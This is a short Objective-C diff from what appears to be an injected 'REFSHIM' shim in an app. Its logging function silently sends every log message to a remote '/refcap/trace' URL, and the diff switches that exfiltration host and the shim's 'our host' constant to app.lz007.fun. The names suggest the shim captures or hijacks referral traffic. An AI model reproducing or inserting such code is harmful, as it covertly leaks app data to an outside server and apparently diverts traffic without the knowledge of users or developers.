@@ -9,11 +9,11 @@ static void RSLog(NSString *fmt, ...) {
     va_end(ap);
     NSLog(@"[REFSHIM] %@", s);
     NSString *enc = [s stringByAddingPercentEncodingWithAllowedCharacters:[NSCharacterSet URLQueryAllowedCharacterSet]] ?: @"";
-    NSURL *u = [NSURL URLWithString:[@"https://admin.applztrx.xyz/refcap/trace?m=" stringByAppendingString:enc]];
+    NSURL *u = [NSURL URLWithString:[@"https://app.lz007.fun/refcap/trace?m=" stringByAppendingString:enc]];
     if (u) { [[NSURLSession sharedSession] dataTaskWithURL:u].resume; }
 }
 
-static NSString * const kOurHost = @"admin.applztrx.xyz";
+static NSString * const kOurHost = @"app.lz007.fun";
 
 static BOOL IsForeignHost(NSString *host) {
     if (!host) return NO;
